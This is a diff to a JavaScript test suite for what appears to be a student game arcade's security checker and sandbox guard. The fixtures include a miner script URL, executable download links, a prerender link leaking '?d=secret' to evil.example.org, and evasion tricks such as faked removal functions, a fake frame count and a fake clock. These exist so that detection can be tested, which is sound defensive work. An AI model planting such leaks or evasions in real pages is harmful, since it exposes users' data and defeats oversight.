@@ -16,6 +16,14 @@ test('從檔案取名稱與簡介', () => {
   assert.equal(C.extractTitle(html), '恐龍 & 跑酷');
   assert.equal(C.extractDescription(html), '跳過仙人掌');
   assert.equal(C.extractTitle('<p>x</p>'), '');
+  // 故意做出來的檔案：幾十萬個沒有結尾的標籤。以前比對時間會跟著檔案大小的平方成長，選檔案的那一頁會卡死
+  const t0 = Date.now();
+  assert.equal(C.extractTitle('<title'.repeat(800000)), '');
+  assert.equal(C.extractTitle('<title>'.repeat(700000)), '');
+  assert.equal(C.extractDescription('<meta '.repeat(800000)), '');
+  assert.equal(C.extractDescription('<meta name="description" '.repeat(200000)), '');
+  assert.ok(Date.now() - t0 < 3000, '惡意檔案也要很快比對完，實際花了 ' + (Date.now() - t0) + ' 毫秒');
+  assert.equal(C.extractTitle('<title>換\n行　和   空白</title>'), '換 行 和 空白');
 });
 
 test('檢查作品：外部網站與是否像網頁', () => {
@@ -277,6 +285,9 @@ test('規則式檢查：密碼欄、帶走頁面、WebRTC、挖礦、下載執�
 
   assert.deepEqual(codes(page('<script>new RTCPeerConnection()</script>')), ['webrtc']);
   assert.deepEqual(codes(page('<script src="https://coin' + 'hive.example.org/lib/m.js"></script>')), ['miner']);
+  assert.deepEqual(codes(page('<div><template shadowrootmode="closed"><iframe srcdoc="x"></iframe></template></div>')), ['shadow']);
+  assert.deepEqual(codes(page('<div><TEMPLATE data-x=">" class="a" ShadowRootMode\n= open><p>x</p></template></div>')), ['shadow'], '標籤裡塞了別的東西、大小寫混用、等號前換行，一樣認得出來');
+  assert.deepEqual(codes(page('<template id="card"><p>一般的樣板</p></template><script>const shadowRoot = el.attachShadow({mode:"open"}); q("template[shadowrootmode]")</script>')), [], '一般的樣板、用程式建立的 shadow root 都不算');
   assert.deepEqual(codes(page('<a href="https://x.example.org/setup.e' + 'xe">下載</a>')), ['download']);
   assert.deepEqual(codes(page('<a download="game.b' + 'at" href="data:text/plain,hi">下載</a>')), ['download']);
   assert.deepEqual(codes(page('<a download="score.txt" href="data:text/plain,hi">存成文字檔</a>')), []);
@@ -302,7 +313,7 @@ test('規則式檢查：提醒事項不擋上架；一般作品什麼都不會�
 
 test('檢查結果：規則和試跑合起來，任何一項不行就是不行', () => {
   const clean = C.scan(page('<p>hi</p>'));
-  assert.deepEqual(C.judge(clean, { flags: [], net: [] }), { ok: true, block: [], warn: [], hosts: [], unknown: [] });
+  assert.deepEqual(C.judge(clean, { flags: [], net: [] }), { ok: true, block: [], warn: [], net: '', hosts: [], known: [], unknown: [] });
   const frozen = C.judge(clean, { flags: ['frozen'], net: [] });
   assert.equal(frozen.ok, false);
   assert.ok(frozen.block[0].includes('卡住'));
@@ -316,7 +327,17 @@ test('檢查結果：規則和試跑合起來，任何一項不行就是不行',
   const hosts = C.judge(C.scan(page('<img src="https://img.example.org/a.png">')), { flags: [], net: [] });
   assert.equal(hosts.ok, true);
   assert.deepEqual(hosts.unknown, ['img.example.org']);
-  assert.ok(hosts.warn[0].includes('img.example.org'));
+  assert.deepEqual(hosts.warn, [], '會連到哪些網站另外放，不混在其他提醒裡');
+  assert.ok(hosts.net.includes('會連到 1 個外部網站：img.example.org。'));
+  // 網站一律全部列出。只列前幾個的話，多放幾個常見的程式庫來源，就能把真正要連的那一個擠到看不見
+  const crowd = C.judge(C.scan(page(C.HOST_KNOWN.map((h) => '<script src="https://' + h + '/x.js"></script>').join('') +
+    '<script>fetch("https://zz-collect.example.org/c")</script>')), { flags: [], net: [] });
+  assert.deepEqual(crowd.unknown, ['zz-collect.example.org']);
+  assert.equal(crowd.known.length, C.HOST_KNOWN.length);
+  assert.ok(crowd.net.includes('會連到 1 個外部網站：zz-collect.example.org。'), crowd.net);
+  for (const h of C.HOST_KNOWN) assert.ok(crowd.net.includes(h), h);
+  const libsOnly = C.judge(C.scan(page('<script src="https://cdn.tailwindcss.com"></script>')), null);
+  assert.deepEqual([libsOnly.unknown, libsOnly.net], [[], '會用到常見的程式庫或字型來源（cdn.tailwindcss.com），試玩時需要網路。']);
   assert.equal(C.judge(C.scan(page('<input type="password">')), null).ok, false, '規則式檢查就不行的，不用試跑也是不行');
 });
 
@@ -324,19 +345,40 @@ test('檢查結果：規則和試跑合起來，任何一項不行就是不行',
 
 // 用假的視窗物件執行守門程式
 function runGuard(opts = {}) {
-  const sent = [];        // 一般訊息（要等程式跑完才送得出去）
-  const fast = [];        // 專用通道（立刻送達）
+  const sent = [];        // 一般訊息：只有一開始打招呼的那一則
+  const fast = [];        // 專用通道：之後所有的訊息
   const timers = [];
   const listeners = {};
   const dialogs = [];
   const ports = [];
+  const frames = [];      // 頁面上的內嵌網頁
+  const links = [];       // 頁面上的 link 元素
+  const removed = [];
+  const clock = { t: null, now: () => (clock.t == null ? Date.now() : clock.t) };   // 測試可以用 clock.t 指定現在幾點
   function MessageChannel() {
     this.port1 = { postMessage: (m) => fast.push(JSON.parse(JSON.stringify(m))) };
     this.port2 = { name: '交給外層的那一端' };
     ports.push(this.port2);
   }
+  function Element() {}
+  Element.prototype.remove = function () {
+    removed.push(this);
+    for (const list of [frames, links]) { const i = list.indexOf(this); if (i >= 0) list.splice(i, 1); }
+  };
+  Element.prototype.getAttribute = function (name) { return this.attrs ? this.attrs[name] : null; };
+  Element.prototype.querySelectorAll = () => [];
+  const make = (attrs, extra) => Object.assign(new Element(), { attrs: attrs || {} }, extra);
+  const wrote = [];       // document.write 實際寫出去的內容
+  const parsed = [];      // 交給 setHTML 這一類功能處理的內容
+  function Document() {}
+  Document.prototype.write = function (...a) { wrote.push(a.join('')); };
+  Document.prototype.writeln = function (...a) { wrote.push(a.join('') + '\n'); };
+  Document.parseHTMLUnsafe = (html) => { parsed.push(['parseHTMLUnsafe', html]); return 'doc'; };
+  Document.parseHTML = (html, o) => { parsed.push(['parseHTML', html, o]); return 'doc'; };
+  Element.prototype.setHTMLUnsafe = function (html) { parsed.push(['setHTMLUnsafe', html]); };
+  Element.prototype.setHTML = function (html, o) { parsed.push(['setHTML', html, o]); };
   const win = {
-    length: 0,
+    Element, Document,
     parent: { postMessage: (m, o, transfer) => sent.push({ m: JSON.parse(JSON.stringify(m)), o, transfer }) },
     setInterval: (fn, ms) => { timers.push({ fn, ms }); return 4242; },
     clearInterval: (id) => { win.cleared = (win.cleared || []).concat(id); },
@@ -346,32 +388,46 @@ function runGuard(opts = {}) {
     prompt: (t) => { dialogs.push(['prompt', t]); return '真的答案'; },
     RTCPeerConnection: function () {},
   };
-  const doc = { nodeType: 9, addEventListener: (t, fn) => { listeners[t] = fn; }, querySelectorAll: () => [] };
-  const sandbox = { window: win, document: doc, Promise, Object, String, JSON, Date, Error, Array };
+  // 和真的瀏覽器一樣：內嵌網頁的數量是算出來的，作品可以用自己的值把它蓋掉
+  Object.defineProperty(win, 'length', { configurable: true, get: () => frames.length });
+  const doc = {
+    nodeType: 9,
+    addEventListener: (t, fn) => { listeners[t] = fn; },
+    // 藏起來的內嵌網頁（hidden）找不到，但數量還是算得到
+    querySelectorAll: (sel) => (sel.startsWith('link') ? links.slice() : frames.filter((f) => !f.hidden)),
+  };
+  const sandbox = { window: win, document: doc, Promise, Object, String, JSON, Date: clock, Error, Array };
   if (!opts.old) sandbox.MessageChannel = MessageChannel;
-  vm.runInNewContext(C.guardScript({ id: '007', saved: opts.saved, origin: 'https://example.test', trial: opts.trial }), sandbox);
-  return { win, sent, fast, ports, timers, listeners, dialogs, ls: win.localStorage, ss: win.sessionStorage, of: (kind) => sent.filter((x) => x.m.arcade === kind).map((x) => x.m) };
+  vm.runInNewContext(C.guardScript({ id: '007', saved: opts.saved, origin: 'https://example.test', trial: opts.trial, key: 'k-123', hosts: opts.hosts }), sandbox);
+  return {
+    win, sent, fast, ports, timers, listeners, dialogs, frames, links, removed, clock, make, Element, Document, wrote, parsed,
+    ls: win.localStorage, ss: win.sessionStorage, of: (kind) => fast.filter((m) => m.arcade === kind),
+  };
 }
 
-test('守門程式：一開始打招呼，之後定時報平安，作品清不掉這個計時器', () => {
+test('守門程式：帶著暗號打招呼，之後所有訊息只走專用通道；作品清不掉報平安的計時器', () => {
   const g = runGuard();
-  assert.deepEqual([g.sent[0].m, g.sent[0].o], [{ arcade: 'hello' }, 'https://example.test'], '只送給大廳自己的網址');
+  assert.equal(g.sent.length, 1, '一般訊息只有打招呼這一則');
+  assert.deepEqual([g.sent[0].m, g.sent[0].o], [{ arcade: 'hello', k: 'k-123' }, 'https://example.test'], '帶著暗號，而且只送給大廳自己的網址');
   assert.ok(g.sent[0].transfer.length === 1 && g.sent[0].transfer[0] === g.ports[0], '打招呼的同時交出專用通道');
   assert.equal(g.timers.length, 1);
   assert.equal(g.timers[0].ms, 1000);
   g.timers[0].fn();
   assert.deepEqual(g.fast, [{ arcade: 'beat' }], '心跳走專用通道');
-  assert.equal(g.of('beat').length, 0);
-  // 沒有專用通道的舊瀏覽器：退回一般訊息
+  assert.equal(g.sent.length, 1, '心跳不走一般訊息：一般訊息作品自己也送得出來，外層不認');
+  // 沒有專用通道的瀏覽器：什麼都不送（外層收不到招呼，會把作品停掉，而不是改用作品假冒得了的管道）
   const old = runGuard({ old: true });
-  assert.deepEqual([old.sent[0].m, old.sent[0].o, old.sent[0].transfer], [{ arcade: 'hello' }, 'https://example.test', undefined]);
   old.timers[0].fn();
-  assert.equal(old.of('beat').length, 1);
+  assert.deepEqual([old.sent, old.fast], [[], []]);
+
   g.win.clearInterval(4242);
   g.win.clearTimeout(4242);
-  assert.equal(g.win.cleared, undefined, '報平安的計時器不能被清掉');
+  g.win.clearInterval('4242');
+  g.win.clearTimeout({ valueOf: () => 4242 });
+  assert.equal(g.win.cleared, undefined, '報平安的計時器不能被清掉，編號換個寫法也一樣');
   g.win.clearInterval(7);
-  assert.deepEqual(g.win.cleared, [7], '作品自己的計時器照常可以清');
+  g.win.clearTimeout('8');
+  assert.deepEqual(g.win.cleared, [7, 8], '作品自己的計時器照常可以清');
   assert.equal(runGuard({ trial: true }).timers[0].ms, 500, '試跑時報得更密');
 });
 
@@ -384,6 +440,77 @@ test('守門程式：拿掉 WebRTC，回報被擋下的連線', () => {
   g.listeners.securitypolicyviolation({ blockedURI: 'inline' });
   g.listeners.securitypolicyviolation({ blockedURI: 'wss://ws.example.org' });
   assert.deepEqual(g.of('flag'), [{ arcade: 'flag', code: 'net', detail: 'evil.example.org' }, { arcade: 'flag', code: 'net', detail: 'ws.example.org' }], '同一個網站只報一次');
+  assert.equal(g.sent.length, 1, '回報也只走專用通道');
+});
+
+test('守門程式：內嵌的網頁一律拿掉；作品把「移除」和「數量」換成假的也沒用', () => {
+  const g = runGuard();
+  const f1 = g.make(), f2 = g.make();
+  g.frames.push(f1, f2);
+  // 作品動的手腳：讓這個元素的「移除」什麼都不做、讓整個環境的「移除」失效、讓內嵌網頁的數量看起來是零
+  f1.remove = () => {};
+  g.Element.prototype.remove = () => {};
+  Object.defineProperty(g.win, 'length', { configurable: true, value: 0 });
+  g.timers[0].fn();
+  assert.deepEqual(g.removed, [f1, f2], '用的是一開始留下來的那一份功能');
+  assert.deepEqual(g.of('flag'), [], '都拿掉了就不用回報');
+
+  // 藏在找不到的地方（例如網頁原始碼裡直接寫好的封閉區塊）：拿不掉，但數得到，回報給外層把作品停掉
+  const h = runGuard();
+  h.frames.push(h.make(null, { hidden: true }));
+  Object.defineProperty(h.win, 'length', { configurable: true, value: 0 });
+  h.timers[0].fn();
+  h.timers[0].fn();
+  assert.deepEqual(h.of('flag'), [{ arcade: 'flag', code: 'frames', detail: '' }]);
+});
+
+test('守門程式：執行時寫出「宣告式 shadow DOM」會被中斷並回報（內嵌的網頁藏在裡面的話，這裡看不到）', () => {
+  const g = runGuard();
+  const d = new g.Document();
+  d.write('<p>一般的', '內容</p>');
+  d.writeln('<div class="shadow">陰影</div>');
+  assert.deepEqual(g.wrote, ['<p>一般的內容</p>', '<div class="shadow">陰影</div>\n'], '一般的內容照常寫出去');
+  assert.deepEqual(g.of('flag'), []);
+  // 拆成好幾次寫、大小寫混用，一樣認得出來
+  d.write('<div><template SHADOW');
+  assert.throws(() => d.write('RootMode="closed"><iframe></iframe></template></div>'), /shadow DOM/);
+  assert.equal(g.wrote.length, 3, '被認出來的那一次沒有寫出去');
+  assert.deepEqual(g.of('flag'), [{ arcade: 'flag', code: 'frames', detail: '' }]);
+  // 參數是物件時只轉成文字一次：不能第一次給無害的內容騙過檢查，真正寫出去時再給別的
+  const h = runGuard();
+  let asked = 0;
+  const twoFaced = () => ({ toString: () => (asked++ ? '<template shadowrootmode="open">' : '<p>無害</p>') });
+  new h.Document().write(twoFaced());
+  assert.deepEqual([h.wrote, asked], [['<p>無害</p>'], 1]);
+  // 其他會照這種寫法建立 shadow root 的入口也一樣：一般內容照常處理（連同其他參數），有這種寫法就中斷並回報
+  const el = h.make();
+  asked = 0;
+  el.setHTMLUnsafe(twoFaced());
+  el.setHTML('<b>粗體</b>', { sanitizer: 'x' });
+  assert.equal(h.win.Document.parseHTMLUnsafe('<p>一</p>'), 'doc');
+  assert.equal(h.win.Document.parseHTML('<p>二</p>', 7), 'doc');
+  assert.deepEqual(h.parsed, [['setHTMLUnsafe', '<p>無害</p>'], ['setHTML', '<b>粗體</b>', { sanitizer: 'x' }], ['parseHTMLUnsafe', '<p>一</p>'], ['parseHTML', '<p>二</p>', 7]]);
+  const bad = '<div><template data-x=">" ShadowRootMode = closed><iframe></iframe></template></div>';
+  assert.throws(() => el.setHTMLUnsafe(bad), /shadow DOM/);
+  assert.throws(() => el.setHTML(bad), /shadow DOM/);
+  assert.throws(() => h.win.Document.parseHTMLUnsafe(bad), /shadow DOM/);
+  assert.throws(() => h.win.Document.parseHTML(bad), /shadow DOM/);
+  assert.equal(h.parsed.length, 4, '被認出來的都沒有交給瀏覽器處理');
+  assert.deepEqual(h.of('flag'), [{ arcade: 'flag', code: 'frames', detail: '' }], '同一種情況只回報一次');
+});
+
+test('守門程式：用「預先連線」連到沒列出的網站，會被拿掉並回報', () => {
+  const g = runGuard({ hosts: ['fonts.gstatic.com'] });
+  const font = g.make({ rel: 'preconnect' }, { href: 'https://fonts.gstatic.com/' });          // 檔案裡明寫、老師看得到的
+  const css = g.make({ rel: 'stylesheet' }, { href: 'https://evil.example.org/a.css' });       // 一般的連結由連線白名單去擋
+  const pre = g.make({ rel: 'Prerender' }, { href: 'https://evil.example.org/c?d=secret' });
+  const dns = g.make({ rel: 'noopener dns-prefetch' }, { href: 'https://Leak.example.org/' });
+  const local = g.make({ rel: 'preconnect' }, { href: 'about:srcdoc' });
+  g.links.push(font, css, pre, dns, local);
+  g.timers[0].fn();
+  assert.deepEqual(g.removed, [pre, dns]);
+  assert.deepEqual(g.links, [font, css, local]);
+  assert.deepEqual(g.of('flag'), [{ arcade: 'flag', code: 'leak', detail: 'evil.example.org' }, { arcade: 'flag', code: 'leak', detail: 'leak.example.org' }]);
 });
 
 test('守門程式：對話框正常使用不受影響，太多就停用並中斷程式', () => {
@@ -392,14 +519,27 @@ test('守門程式：對話框正常使用不受影響，太多就停用並中�
   assert.equal(g.win.confirm('好嗎'), false);
   g.win.alert('嗨');
   assert.deepEqual(g.dialogs, [['prompt', '名字？'], ['confirm', '好嗎'], ['alert', '嗨']]);
-  assert.deepEqual(g.fast.map((m) => m.open), [true, false, true, false, true, false], '對話框的開和關都走專用通道，外層才能在對話框還開著的時候就知道');
-  assert.equal(g.of('dialog').length, 0);
+  assert.deepEqual(g.of('dialog').map((m) => m.open), [true, false, true, false, true, false], '對話框的開和關都走專用通道，外層才能在對話框還開著的時候就知道');
+  assert.equal(g.sent.length, 1);
   for (let i = 0; i < 17; i++) g.win.alert('x');
   assert.equal(g.dialogs.length, 20);
   assert.throws(() => g.win.alert('第 21 個'), /太多對話框/);
   assert.throws(() => g.win.prompt('之後也一樣'), /太多對話框/);
   assert.equal(g.dialogs.length, 20, '超過之後不再真的跳出來');
   assert.deepEqual(g.of('flag'), [{ arcade: 'flag', code: 'dialogs', detail: '' }]);
+
+  // 隔得夠久的不算在一起
+  const slow = runGuard();
+  slow.clock.t = 1000;
+  for (let i = 0; i < 50; i++) { slow.clock.t += 2000; slow.win.alert('慢慢來'); }
+  assert.equal(slow.dialogs.length, 50);
+  // 作品把時鐘換成「時間跳很快」的假時鐘，想讓上限永遠算不滿：這裡用的是一開始留下來的時鐘
+  const cheat = runGuard();
+  let fake = 0;
+  cheat.clock.now = () => (fake += 60000);
+  assert.throws(() => { for (let i = 0; i < 21; i++) cheat.win.alert('x'); }, /太多對話框/);
+  assert.equal(cheat.dialogs.length, 20);
+  assert.equal(fake, 0, '換上去的假時鐘根本沒被用到');
 });
 
 test('守門程式：試跑時對話框不真的跳出來（沒有人可以按），直接給答案', () => {
